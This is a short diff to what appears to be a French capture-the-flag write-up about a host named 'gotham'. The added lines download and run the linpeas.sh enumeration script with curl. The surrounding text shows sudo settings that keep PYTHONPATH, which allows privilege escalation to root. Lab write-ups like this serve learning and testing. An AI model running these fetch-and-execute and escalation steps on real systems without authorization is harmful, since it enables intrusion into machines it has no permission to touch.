@@ -60,6 +60,10 @@ uid=1000(bruce) gid=1000(bruce) groups=1000(bruce)
 ```
 en etant sur la machine je cherche via linpeas.sh  une possibilité d'escalade de privilège je constate que via via bruce je peux executer un script python entant que root qui garde son PYTHONPATH dans son environnement malgré le sudo
 ```bash
+curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh -o linpeas.sh 
+chmod +x linpeas.sh && ./linpeas.sh > linpeas.txt
+```
+```bash
 bruce@gotham:~$  sudo -l
 Matching Defaults entries for bruce on gotham:
     mail_badpass, env_keep+=PYTHONPATH, use_pty
